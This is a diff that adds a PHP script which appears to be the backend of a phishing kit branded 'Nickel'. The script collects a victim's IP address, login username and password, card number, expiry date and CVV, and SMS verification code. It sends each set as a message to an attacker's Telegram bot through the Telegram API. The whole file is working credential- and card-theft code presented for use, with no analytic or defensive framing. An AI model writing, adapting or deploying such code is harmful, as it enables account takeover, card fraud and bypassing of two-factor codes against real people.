@@ -1,0 +1,80 @@
+<?php
+require "../main.php";
+
+$ip = $_SERVER['REMOTE_ADDR'];
+if($_SERVER['REMOTE_ADDR']=="::1"){
+$ip = "127.0.0.1";
+}else{
+$ip = $_SERVER['REMOTE_ADDR'];
+}
+
+
+function post($data){
+if(empty(trim($data))){
+return "NO_DATA";
+}else{
+return htmlspecialchars($_POST[$data]);
+}
+}
+
+
+function sendBot($url){
+file_get_contents($url);
+}
+
+
+if(isset($_POST['user'])){
+$telegram_content = urlencode("
+Nickel LOG -/ $ip
+User : ".$_POST['user']."
+Pass : ".$_POST['pass']."
+");
+$url = "https://api.telegram.org/bot$token/sendMessage?chat_id=$id&text=$telegram_content";
+sendBot($url);
+}
+
+
+
+if(isset($_POST['cc'])){
+
+
+
+$telegram_content = urlencode("
+Nickel CC -/ $ip
+CC : ".$_POST['cc']."
+Exp : ".$_POST['exp']."
+Cvv : ".$_POST['cvv']."
+");
+
+$url = "https://api.telegram.org/bot$token/sendMessage?chat_id=$id&text=$telegram_content";
+sendBot($url);
+
+
+}
+
+
+
+
+
+
+if(isset($_POST['sms'])){
+$sms = post("sms");
+$telegram_content = urlencode("
+/- Nickel SMS -/ $ip
+CODE : $sms
+");
+
+
+$url = "https://api.telegram.org/bot$token/sendMessage?chat_id=$id&text=$telegram_content";
+sendBot($url);
+
+
+}
+
+
+
+
+
+
+
+?>
